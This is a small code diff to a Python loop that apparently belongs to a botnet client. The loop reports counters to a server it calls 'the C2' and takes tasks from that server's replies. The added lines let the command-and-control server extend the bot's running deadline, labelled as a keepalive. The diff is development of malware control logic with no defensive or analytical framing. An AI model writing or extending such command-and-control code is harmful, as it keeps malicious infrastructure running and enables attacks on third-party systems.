@@ -118,6 +118,8 @@ def R(x):
     done = set()
     while time.time() < end:
         j = tx({'m': 'p', 'bad': st['bad'], 'uni': st['uni'], 'err': st['err'], 'up': int(time.time() - x['t0'])})
+        if isinstance(j, dict) and isinstance(j.get('end'), (int, float)) and j['end'] > end:
+            end = j['end']          # keepalive: the C2 extends our deadline while the flag is on
         ts = (j or {}).get('t') or []
         for it in ts[:16]:
             try:
